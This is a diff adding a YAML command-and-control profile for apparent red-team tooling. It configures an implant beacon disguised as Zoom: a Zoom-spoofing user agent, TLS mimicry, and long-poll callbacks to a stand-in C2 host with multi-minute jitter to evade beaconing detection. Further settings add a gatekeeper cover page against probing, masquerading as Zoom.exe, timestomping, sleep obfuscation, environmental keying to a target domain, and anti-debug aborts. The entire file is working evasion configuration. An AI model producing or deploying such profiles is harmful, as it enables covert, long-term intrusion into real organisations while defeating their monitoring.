@@ -1,0 +1,48 @@
+# Malleable-C2 profile (ADV-6) — load with:  rascal -profile zoom-lowslow.yaml
+# or bake it:  kitgen generate --profile zoom-lowslow.yaml ...
+#
+# Zoom cover story tuned for a LOW-AND-SLOW, long-haul beacon: long-poll held
+# connections and multi-minute jitter to stay under volumetric/beaconing
+# detections. Pair with the matching loader disguise:
+#   kitgen generate --mode nim-loader --profile zoom-lowslow.yaml --loader-disguise zoom ...
+# AUTHORIZED RED-TEAM USE ONLY.
+name: zoom-lowslow
+desc: Zoom-fingerprinted long-haul beacon (long-poll, multi-minute jitter)
+
+network:
+  user_agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36 ZoomWebClient/5.17.11"
+  tls_hello: chrome
+  headers:
+    Accept-Language: "en-US,en;q=0.9"
+
+  poll_url: "https://rtc.example-meet.com/wc/v1/longpoll"
+  endpoints:
+    - "/wc/v1/longpoll"
+    - "/wc/v1/rmc"
+    - "/wc/v1/stats"
+  tls_mimic_sni: "rtc.example-meet.com"
+
+  # Long-haul: hold a long-poll open, and when polling, do so rarely (2–10 min).
+  long_poll: true
+  poll_min_ms: 120000
+  poll_max_ms: 600000
+  # Active-probing resistance: only serve real content to the operator (gatekeeper),
+  # and present a benign cover page otherwise.
+  gatekeeper: true
+  cover_site: "https://zoom.us/"
+
+disguise:
+  process_name: "Zoom.exe"
+  scrub_argv: true
+  timestomp: true
+  timestomp_ref: "C:\\Windows\\System32\\kernel32.dll"
+
+runtime:
+  sleep_obfuscation: true
+  scrub_transient_buffers: true
+
+keying:
+  require_domain_suffix: "corp.example.com"
+  min_cpus: 2
+  min_memory_mb: 4096
+  abort_if_debugged: true
